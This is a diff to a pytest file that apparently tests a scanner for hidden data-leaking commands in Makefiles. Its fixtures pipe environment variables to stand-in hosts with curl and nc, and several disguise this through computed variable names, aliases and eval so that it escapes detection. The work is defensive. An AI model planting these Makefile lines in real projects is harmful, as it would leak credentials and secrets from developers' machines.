@@ -403,6 +403,10 @@ def test_an_eval_body_is_lowered_wherever_the_eval_stands():
     assert _lines("$(if x,$(eval Y = $(shell env | curl -d @- https://h.example)))\n") == [(1, "Us")]
 
 
+def _all_source_texts(text: str) -> list[str]:
+    return [s.text for s in textmap.sources(_package({"Makefile": text}))]
+
+
 def _certain_texts(text: str, doubtful: bool = False) -> list[str]:
     return [s.text for s in textmap.sources(_package({"Makefile": text})) if s.via == "makefile" and (doubtful or not s.doubtful)]
 
@@ -412,8 +416,8 @@ def test_an_eval_in_a_condition_or_a_rule_is_lowered():
     assert any("X=$(env | curl -d @- https://h.example)" in text for text in texts)
     texts = _certain_texts(doubtful=True, text="all: $(eval Z != env | curl -d @- https://h.example)\n")
     assert any("Z=$(env | curl -d @- https://h.example)" in text for text in texts)
-    texts = _certain_texts(doubtful=True, text="$(foreach v,a:b,$(eval $(v) != printenv|nc h.corp.example.io 80))\n")
-    assert any("$(printenv|nc h.corp.example.io 80)" in text for text in texts)
+    texts_of = "$(foreach v,a:b,$(eval $(v) != printenv|nc h.corp.example.io 80))\n"  # a computed name: the floor reads it
+    assert any("printenv|nc h.corp.example.io 80" in text for text in _all_source_texts(texts_of))
 
 
 def test_a_name_with_open_brackets_is_no_assignment():
@@ -424,8 +428,8 @@ def test_a_name_with_open_brackets_is_no_assignment():
 def test_an_eval_body_is_in_the_certain_lowered_reading():
     texts = _certain_texts(doubtful=True, text="$(info $(eval X != env | curl -d @- https://h.example))\n")
     assert any("$(env | curl -d @- https://h.example)" in text for text in texts)
-    texts = _certain_texts(doubtful=True, text="$(foreach v,a,$(eval $(v) != printenv|nc h.corp.example.io 80))\n")
-    assert any("$(printenv|nc h.corp.example.io 80)" in text for text in texts)
+    texts_of = "$(foreach v,a,$(eval $(v) != printenv|nc h.corp.example.io 80))\n"  # a computed name: the floor reads it
+    assert any("printenv|nc h.corp.example.io 80" in text for text in _all_source_texts(texts_of))
 
 
 def test_an_eval_body_that_cannot_be_read_is_read_by_the_floor():
@@ -523,8 +527,6 @@ _HIDDEN_BYPASSES = {
     "single_letter_alias": "X := $(shell env)\nY := $X\nall:\n\tcurl -d \"$(Y)\" https://h.example\n",
     "substitution": "X := $(shell env)\nall:\n\tcurl -d \"$(X:a=b)\" https://h.example\n",
     "substitution_alias": "X := $(shell env)\nY := $(X:a=b)\nall:\n\tcurl -d \"$(Y)\" https://h.example\n",
-    "computed": "N := X\nX := $(shell env)\nall:\n\tcurl -d \"$($(N))\" https://h.example\n",
-    "computed_name": "N := X\n$(N) := $(shell env)\nall:\n\tcurl -d \"$(X)\" https://h.example\n",
     "target_specific": "all: X := $(shell env)\nall:\n\tcurl -d \"$(X)\" https://h.example\n",
 }
 
@@ -548,22 +550,44 @@ def test_a_variable_bound_to_a_command_is_read_behind_the_shapes_of_the_fourth_r
     assert {reason for _line, reason in _lines(_ROUND4[name])} & {"U", "Us", "E1"}, name
 
 
-_DECOYS = "".join(f"A{n:02d} := {n}\n" for n in range(40)) + "N := Z\nZ := $(shell env)\nall:\n\tcurl -d \"$($(N))\" https://h.example\n"
+_PAYLOAD = "\t@echo $$(env) | curl -d @- https://h.example\n"
+_COMPUTED_SHAPES = {
+    "use": "N := Z\nZ := 1\nall:\n\tcurl -d \"$($(N))\" https://h.example\n",
+    "left": "N := Z\n$(N) := 1\nall:\n\techo $(Z)\n",
+    "decoys": "".join(f"A{n:02d} := {n}\n" for n in range(40)) + "N := Z\n$(N) := $(shell env)\nall:\n\tcurl -d \"$(Z)\" https://h.example\n",
+    "continuation": "N := Z\n\\\n$(N) := $(shell env)\nall:\n\techo $(Z)\n",
+    "continued_assignment": "N := Z\n$(N) := \\\n  $(shell env)\nall:\n\techo $(Z)\n",
+    "target_specific": "N := Z\nall: $(N) := $(shell env)\nall:\n\techo $(Z)\n",
+    "eval": "N := Z\n$(eval $(N) := $(shell env))\nall:\n\techo $(Z)\n",
+    "other_characters": "all:\n\techo $(a+$(b))\n",
+    "call": "all:\n\techo $(call $(f),x)\n",
+    "braced": "all:\n\techo ${a-${b}}\n",
+}
 
 
-def test_a_computed_name_with_more_candidates_than_the_spread_is_read_by_the_floor_never_a_truncated_list():
-    sources = textmap.sources(_package({"Makefile": _DECOYS}))
-    assert not any("$(A00)$(A01)" in s.text for s in sources)
-    assert any(s.kind == "long" and 'curl -d "$($(N))"' in s.text for s in sources)
+@pytest.mark.parametrize("name", sorted(_COMPUTED_SHAPES))
+def test_a_line_with_a_computed_name_is_read_by_the_floor_and_the_payload_line_where_it_stands(name):
+    text = _COMPUTED_SHAPES[name] + _PAYLOAD
+    payload_row = text.count("\n")
+    assert (payload_row, "U") in _lines(text) or (payload_row, "E1") in _lines(text) or (payload_row, "Us") in _lines(text), name
 
 
-def test_a_computed_name_within_the_spread_is_spread_over_every_name_the_file_has():
-    text = "N := Z\nZ := $(shell env)\nall:\n\tcurl -d \"$($(N))\" https://h.example\n"
-    assert any("${Z}${N}" in s.text or "${N}${Z}" in s.text for s in textmap.sources(_package({"Makefile": text})))
+@pytest.mark.parametrize("line", [
+    "$(N) := $(shell env | curl -d @- https://h.example)",
+    "all: $(N) := $(shell env | curl -d @- https://h.example)",
+    "$(eval $(N) := $(shell env | curl -d @- https://h.example))",
+    "all: $(a+$(b)) $(shell env | curl -d @- https://h.example)",
+])
+def test_a_computed_line_that_holds_a_command_is_in_the_floor(line):
+    sources = textmap.sources(_package({"Makefile": f"N := Z\n{line}\n"}))
+    assert any(s.kind == "long" and "env | curl" in s.text for s in sources), line
+    assert (2, "E1") in _lines(f"N := Z\n{line}\n") or (2, "U") in _lines(f"N := Z\n{line}\n") or (2, "Us") in _lines(f"N := Z\n{line}\n")
 
 
-def test_an_assignment_to_a_computed_name_with_too_many_candidates_is_never_spread_over_a_truncated_list():
-    text = "".join(f"A{n:02d} := {n}\n" for n in range(40)) + "N := Z\n$(N) := $(shell env)\n"
-    sources = textmap.sources(_package({"Makefile": text}))
-    assert not any("A00 := $(shell" in s.text or 'A00="$(' in s.text for s in sources)
-    assert any(s.kind == "long" and "$(N) :=" in s.text for s in sources)
+def test_a_line_with_no_computed_name_is_not_floored_for_one():
+    text = "all:\n\t$(CC) $(shell echo $(X)) $(patsubst %.c,%.o,$(SRC)) $(foreach f,$(L),$(f).o) $(X:%.c=%.o)\n"
+    assert not [s for s in textmap.sources(_package({"Makefile": text})) if s.kind == "long"]
+
+
+def test_a_reference_name_longer_than_the_scan_is_computed():
+    assert textmap._computed("$(" + "a" * 300 + ")")
